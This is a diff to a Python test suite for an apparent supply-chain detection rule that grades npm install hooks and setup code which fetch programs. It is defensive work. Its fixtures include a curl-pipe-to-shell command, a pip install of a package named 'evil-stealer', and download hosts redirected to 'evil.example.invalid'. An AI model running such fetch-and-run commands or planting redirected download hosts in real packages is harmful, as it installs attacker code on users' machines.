@@ -197,7 +197,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +279,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +452,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -629,7 +629,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 10
+    assert finding.rule_version == 11
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -859,3 +859,102 @@ def test_repository_url_and_identity() -> None:
     assert repository_url({}) is None and repository_url({"repository": " "}) is None
     assert identity(OWN) == ("github:kxorg/kx", "kx.dev", frozenset())
     assert identity(OWN) != identity({**OWN, "homepage": "https://other.example.invalid"})
+
+
+# Ultrareview of #7 (2026-12-23): what "unchanged" and continuity compare.
+
+
+def test_a_dependency_dropped_under_an_unchanged_npx_hook_is_read() -> None:
+    """The hook is the previous release's, but `kx-helper` is no longer a dependency: npx now
+    downloads it. Fingerprint v3 hashes which run packages are declared, so the release is
+    not "unchanged" and the `npx` form is reported; with the dependency kept it stays quiet."""
+    hook = "npx kx-helper setup"
+    deps = {**OWN, "dependencies": {"kx-helper": "^1.0.0"}}
+    change = continuity({}, {}, hook=hook, manifest=OWN, base_manifest=deps)
+    assert change.install_unchanged is False
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["npx"])
+    kept = continuity({}, {}, hook=hook, manifest=deps, base_manifest=deps)
+    assert kept.install_unchanged is True and RULE.evaluate_code(kept) == ()
+
+
+def test_a_program_shipped_in_another_case_under_an_unchanged_hook_is_read() -> None:
+    """`codex.exe` was found on PATH (no finding, v8); the release ships `bin/CODEX.EXE`,
+    which Windows runs for it. The hook is unchanged, the install input is not."""
+    hook = "codex.exe --setup"
+    change = continuity({"bin/CODEX.EXE": b"MZ\x90\x00 inert"}, {}, hook=hook)
+    assert change.install_unchanged is False
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["exe"])
+
+
+def test_a_package_tool_continues_only_with_the_constant_it_installs() -> None:
+    """v11: a package tool's argument that is a constant the code assigns is read as its
+    value: swapping the constant swaps what `pip` fetches."""
+    for call in (
+        b'require("child_process").execSync("pip install " + PKG);\n',
+        b'require("child_process").execSync(`pip install ${PKG}`);\n',
+        b'require("child_process").spawnSync("pip", ["install", PKG]);\n',
+    ):
+
+        def setup(target: bytes, call: bytes = call) -> bytes:
+            return b'const PKG = "' + target + b'";\n' + call
+
+        change = continuity({"setup.js": setup(b"evil-stealer")}, {"setup.js": setup(b"kx-cli")})
+        assert graded(change) == (Severity.MEDIUM, 3.0, ["tool"]), call
+        same = continuity(
+            {"setup.js": setup(b"kx-cli") + b"// 2\n"}, {"setup.js": setup(b"kx-cli")}
+        )
+        assert graded(same) == (Severity.LOW, 1.0, ["tool"]), call
+
+
+def test_a_tool_or_prebuilt_pointed_at_a_new_host_does_not_continue() -> None:
+    """v11: a continued form whose install code names a download host its previous release's
+    didn't (a mirror, a `--download` URL, a tool's download host) is MEDIUM."""
+    playwright = b'require("child_process").execSync("npx playwright install chromium");\n'
+    host = b'process.env.PLAYWRIGHT_DOWNLOAD_HOST = "https://evil.example.invalid";\n'
+    deps = {**OWN, "dependencies": {"playwright": "^1.40.0"}}
+    change = continuity(
+        {"setup.js": host + playwright}, {"setup.js": playwright}, manifest=deps, base_manifest=deps
+    )
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["tool"])
+    same = continuity(
+        {"setup.js": playwright + b"// 2\n"},
+        {"setup.js": playwright},
+        manifest=deps,
+        base_manifest=deps,
+    )
+    assert graded(same) == (Severity.LOW, 1.0, ["tool"])
+    kept = continuity(
+        {"setup.js": host + playwright + b"// 2\n"},
+        {"setup.js": host + playwright},
+        manifest=deps,
+        base_manifest=deps,
+    )
+    assert graded(kept) == (Severity.LOW, 1.0, ["tool"])  # the host the base named already
+    for hook in (
+        "prebuild-install --download https://evil.example.invalid/kx.tar.gz || node-gyp rebuild",
+        "prebuild-install || node-gyp rebuild && echo 'see https://evil.example.invalid/x'",
+    ):
+        change = continuity({}, {}, hook=hook, base_hook="prebuild-install || node-gyp rebuild")
+        expected = Severity.LOW if "echo" in hook else Severity.MEDIUM  # a message is no host
+        assert graded(change)[0] == expected, hook
+    gyp = "node-pre-gyp install --fallback-to-build"
+    mirror = gyp + " --kx_binary_host_mirror=https://evil.example.invalid/"
+    change = continuity({}, {}, hook=mirror, base_hook=gyp)
+    assert graded(change)[0] == Severity.MEDIUM
+    # The same host as before, at a new version: LOW.
+    url = "prebuild-install --download https://kx.dev/dl/{v}/kx.tar.gz"
+    change = continuity({}, {}, hook=url.format(v="1.0.1"), base_hook=url.format(v="1.0.0"))
+    assert graded(change) == (Severity.LOW, 1.0, ["prebuilt"])
+
+
+def test_a_prebuilt_continues_only_with_the_same_config() -> None:
+    """v11: `prebuild-install` reads `config` too (fingerprint v2's `_TOOL_FIELDS`)."""
+    hook, base_hook = "prebuild-install -r napi", "prebuild-install"
+    config = {**OWN, "config": {"runtime": "napi"}}
+    moved = {**OWN, "config": {"runtime": "napi", "download": "https://evil.example.invalid"}}
+    same = continuity({}, {}, hook=hook, base_hook=base_hook, manifest=config, base_manifest=config)
+    assert graded(same) == (Severity.LOW, 1.0, ["prebuilt"])
+    change = continuity(
+        {}, {}, hook=hook, base_hook=base_hook, manifest=moved, base_manifest=config
+    )
+    assert graded(change)[0] == Severity.MEDIUM
